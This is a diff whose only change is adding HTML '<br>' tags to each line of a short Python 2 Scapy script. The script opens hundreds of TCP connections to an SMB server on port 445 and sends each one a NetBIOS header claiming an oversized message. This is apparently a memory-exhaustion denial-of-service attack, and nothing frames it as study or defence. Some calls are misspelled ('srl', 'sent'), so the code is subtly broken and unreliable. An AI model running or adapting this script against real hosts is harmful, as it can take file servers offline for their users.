@@ -1,24 +1,24 @@
-from scapy.all import *
-import sys
-
-p0 = int(sys.argv[1])
-
-conf.L3socket
-conf.L3socket=L3RawSocket
-
-i = IP()
-i.dst = "172.16.16.137"
-t = TCP()
-t.dport = 445
-
-for p in range (p0,p0+700):
-  print p
-  t.sport = p
-  t.flags = "S"
-  
-  r = srl(i/t)
-  rt = r[TCP]
-  t.ack = rt.seq + 1
-  t.flags = "A"
-  sbss = '\x00\x01\xff\xff'
-  sent(i/t/sbss)
+from scapy.all import *<br>
+import sys<br>
+<br>
+p0 = int(sys.argv[1])<br>
+<br>
+conf.L3socket<br>
+conf.L3socket=L3RawSocket<br>
+<br>
+i = IP()<br>
+i.dst = "172.16.16.137"<br>
+t = TCP()<br>
+t.dport = 445<br>
+<br>
+for p in range (p0,p0+700):<br>
+  print p<br>
+  t.sport = p<br>
+  t.flags = "S"<br>
+  <br>
+  r = srl(i/t)<br>
+  rt = r[TCP]<br>
+  t.ack = rt.seq + 1<br>
+  t.flags = "A"<br>
+  sbss = '\x00\x01\xff\xff'<br>
+  sent(i/t/sbss)<br>
